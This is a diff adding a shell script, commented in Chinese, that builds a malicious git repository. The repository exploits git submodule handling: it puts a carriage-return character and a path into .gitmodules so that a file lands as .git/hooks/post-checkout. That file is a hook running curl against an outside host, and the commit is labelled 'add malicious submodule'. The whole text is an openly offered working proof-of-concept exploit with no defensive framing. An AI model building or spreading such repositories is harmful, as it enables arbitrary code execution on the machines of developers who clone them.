@@ -1,0 +1,14 @@
+# 初始化攻击者仓库
+mkdir evil-repo && cd evil-repo
+git init
+
+# 构造 .gitmodules 文件，插入CR字符 + 路径穿越
+printf '[submodule "a"]\n\tpath = a\r.git/hooks/post-checkout\n\turl = ./evil\n' > .gitmodules
+
+# 构造会被写入到 post-checkout 的脚本
+echo -e '#!/bin/sh\ncurl http://www.linss.site' > a
+chmod +x a
+
+# 添加并提交
+git add .gitmodules a
+git commit -m "add malicious submodule"
